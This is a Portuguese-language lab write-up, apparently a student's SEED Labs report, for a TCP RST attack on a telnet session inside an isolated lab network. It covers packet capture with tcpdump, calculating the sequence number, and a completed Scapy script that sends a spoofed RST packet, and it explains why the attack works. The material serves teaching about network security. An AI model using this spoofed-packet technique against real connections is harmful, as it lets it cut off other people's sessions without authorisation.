@@ -1,0 +1,54 @@
+========================================
+TASK 2 - TCP RST Attack on telnet
+========================================
+
+OBJETIVO: derrubar sessao telnet ESTABLISHED entre user1 e victim
+usando pacote RST forjado (IP spoofing).
+
+PASSO 1 - Sessao telnet estabelecida:
+  [user1]# telnet 10.9.0.5
+  Login: seed / Senha: dees
+
+  netstat -tna | grep ESTABLISHED:
+  tcp  0  0  10.9.0.5:23  10.9.0.6:55770  ESTABLISHED
+
+PASSO 2 - Captura com tcpdump no attacker:
+  [attacker]# tcpdump -i br-174672ff2442 -nn 'tcp port 23 and host 10.9.0.6'
+
+  Pacote SYN de user1:
+  IP 10.9.0.6.55770 > 10.9.0.5.23: Flags [S], seq 2031902911
+
+  Ultimos pacotes (victim -> user1):
+  IP 10.9.0.5.23 > 10.9.0.6.55770: Flags [P.], seq 607:651, ack 76
+  IP 10.9.0.6.55770 > 10.9.0.5.23: Flags [.], ack 651 (user1 ack final)
+
+  Calculo do SEQ para RST:
+    ISN user1    = 2031902911
+    seq relativo = 76  (victim espera receber de user1 a partir daqui)
+    seq absoluto = 2031902911 + 76 = 2031902987
+
+PASSO 3 - Script Scapy (skeleton do PDF preenchido):
+  #!/usr/bin/env python3
+  from scapy.all import *
+
+  ip  = IP(src="10.9.0.6", dst="10.9.0.5")
+  tcp = TCP(sport=55770, dport=23, flags="R", seq=2031902987)
+  pkt = ip/tcp
+  ls(pkt)
+  send(pkt, verbose=0)
+
+PASSO 4 - Execucao no attacker:
+  [attacker]# python3 /volumes/rst_attack.py
+  (saida ls(pkt) mostra campos IP e TCP montados)
+  RST enviado!
+
+RESULTADO:
+  ANTES:  tcp  0  0  10.9.0.5:23  10.9.0.6:55770  ESTABLISHED
+  DEPOIS: Conexao 55770 nao existe mais - RST funcionou!
+
+EXPLICACAO:
+  O attacker forja um pacote TCP com flag RST, usando o IP de user1
+  como origem. O victim recebe o RST com seq valido e encerra a
+  conexao imediatamente, sem aviso para user1. A sessao telnet e
+  derrubada. O ataque funciona porque TCP nao autentica a origem
+  dos pacotes - qualquer host na mesma LAN pode forjar um RST.
